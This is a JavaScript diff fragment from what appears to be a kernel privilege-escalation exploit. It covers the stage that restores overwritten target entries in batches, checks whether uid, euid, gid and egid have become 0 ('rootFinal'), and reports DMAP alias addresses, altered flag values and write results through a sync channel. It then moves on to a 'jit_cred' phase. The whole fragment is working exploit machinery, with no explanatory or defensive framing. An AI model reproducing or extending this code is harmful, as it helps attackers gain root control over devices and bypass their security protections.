+          const ok = (r[0] === 0 && r[1] === P756_SZ && r[2] === 0 && r[3] === P756_SZ && r[4] === 0x1c && r[5] === 0x1c && r[6] === 0 && r[7] === 0);
+          batchOk = batchOk && ok;
+          last = r;
+        }
+        q.restoreAllOk = q.restoreAllOk && batchOk;
+        q.restoreLast = last;
+        q.restoreIdx += q.restoreBatchN;
+        q.restoreDid = false;
+        q.restoreBatchN = 0;
       }
-      q.phase = 'cleanup';
+      const total = (q.targets || []).length;
+      if (q.restoreIdx >= total) {
+        const uidR = rv('uidR2'), euidR = rv('euidR2'), gidR = rv('gidR2'), egidR = rv('egidR2');
+        q.uidR2 = uidR; q.euidR2 = euidR; q.gidR2 = gidR; q.egidR2 = egidR;
+        q.dbgRootFinal = (q.rootOk && uidR === 0 && euidR === 0 && gidR === 0 && egidR === 0);
+        const rl = q.restoreLast || [-2, -2, -2, -2, -2, -2, -2, -2];
+        const to = total === 0 ? true : q.restoreAllOk;
+        if (q.restoreKind === 'K') {
+          const h64 = (x) => '0x' + BigInt.asUintN(64, x).toString(16).padStart(16, '0');
+          const post = q.vPost.length === 4 ? q.vPost : [0n, 0n, 0n, 0n];
+          p756Sync('P756K', `alias=${h64(q.dmapAlias)}|postSf=${h64(post[0])}|postT=${h64(post[1])}|postQa=${h64(post[2])}|postUt=${h64(post[3])}|newSf=${h64(q.flagsNew[0])}|newT=${h64(q.flagsNew[1])}|newQa=${h64(q.flagsNew[2])}|newUt=${h64(q.flagsNew[3])}|readMatch=${q.vMatch ? 1 : 0}|wrRet=${q.writeRet.join(',')}|restore=${rl.join(',')}|restoreOk=${to ? 1 : 0}|restored=${q.restoreIdx}/${total}|uidR=${uidR}|euidR=${euidR}|gidR=${gidR}|egidR=${egidR}|rootFinal=${q.dbgRootFinal ? 1 : 0}|verifyOk=${q.verifyOk ? 1 : 0}|err=${err}`);
+        } else {
+          p756Sync('P756R', `alias=${q.dmapAlias.toString(16)}|restore=${rl.join(',')}|restoreOk=${to ? 1 : 0}|restored=${q.restoreIdx}/${total}|uidR=${uidR}|euidR=${euidR}|gidR=${gidR}|egidR=${egidR}|rootFinal=${q.dbgRootFinal ? 1 : 0}|err=${err}`);
+        }
+        q.phase = 'cleanup';
+      }
       return false;
     }
     if (ph === 'jit_cred') {
